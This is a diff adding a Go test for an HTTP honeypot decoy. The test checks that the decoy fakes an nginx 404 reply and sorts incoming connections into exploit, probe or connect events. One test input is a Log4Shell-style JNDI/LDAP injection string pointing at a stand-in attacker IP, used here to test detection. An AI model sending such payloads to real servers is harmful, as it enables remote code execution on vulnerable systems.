@@ -323,3 +323,68 @@ func TestLoginEventIsNeverCounted(t *testing.T) {
 		t.Fatalf("login event = %+v", ev)
 	}
 }
+
+func TestHTTPDecoy(t *testing.T) {
+	port := freePort(t)
+	cfg := config.Default().Sources.Honeypot
+	cfg.Listen = "127.0.0.1"
+	cfg.ReadTimeout = config.Duration(500 * time.Millisecond)
+	cfg.Ports = []config.HoneypotPort{{Port: port, Name: "http", Protocol: "http", Categories: []int{14}}}
+	out := make(chan event.Event, 8)
+	h := &Honeypot{Cfg: &cfg, Out: out, Health: event.NewHealth(),
+		Logger: slog.New(slog.NewTextHandler(io.Discard, nil)), Now: time.Now}
+	ctx, cancel := context.WithCancel(context.Background())
+	done := make(chan struct{})
+	go func() { _ = h.Run(ctx); close(done) }()
+	defer func() { cancel(); <-done }()
+
+	send := func(payload string) (string, event.Event) {
+		t.Helper()
+		var conn net.Conn
+		var err error
+		for i := 0; i < 50; i++ {
+			if conn, err = net.Dial("tcp", "127.0.0.1:"+strconv.Itoa(port)); err == nil {
+				break
+			}
+			time.Sleep(20 * time.Millisecond)
+		}
+		if err != nil {
+			t.Fatal(err)
+		}
+		defer conn.Close()
+		if payload != "" {
+			_, _ = conn.Write([]byte(payload))
+		}
+		_ = conn.SetReadDeadline(time.Now().Add(2 * time.Second))
+		reply, _ := io.ReadAll(conn)
+		select {
+		case ev := <-out:
+			return string(reply), ev
+		case <-time.After(3 * time.Second):
+			t.Fatal("no event")
+		}
+		return "", event.Event{}
+	}
+
+	reply, ev := send("GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\r\nHost: x\r\nUser-Agent: Mozilla/5.0\r\n\r\n")
+	if !strings.HasPrefix(reply, "HTTP/1.1 404 Not Found\r\n") || !strings.Contains(reply, "Server: nginx") {
+		t.Fatalf("reply = %q", reply)
+	}
+	head, body, _ := strings.Cut(reply, "\r\n\r\n")
+	if !strings.Contains(head, "Content-Length: "+strconv.Itoa(len(body))+"\r\n") {
+		t.Fatalf("Content-Length does not match the body: %q", head)
+	}
+	if ev.Kind != event.KindExploit || fmt.Sprint(ev.Categories) != "[14 21]" ||
+		ev.Detail != `GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\nUser-Agent: Mozilla/5.0` {
+		t.Fatalf("exploit event = %+v", ev)
+	}
+	if _, ev = send("GET / HTTP/1.1\r\nHost: x\r\n\r\n"); ev.Kind != event.KindProbe || fmt.Sprint(ev.Categories) != "[14]" {
+		t.Fatalf("plain request = %+v", ev)
+	}
+	if reply, ev = send("\x16\x03\x01\x00\xa5\x01\x00\x00\xa1\x03\x03"); ev.Kind != event.KindProbe || reply != "" {
+		t.Fatalf("TLS hello: reply %q, event %+v", reply, ev)
+	}
+	if _, ev = send(""); ev.Kind != event.KindConnect {
+		t.Fatalf("silent connection = %+v", ev)
+	}
+}
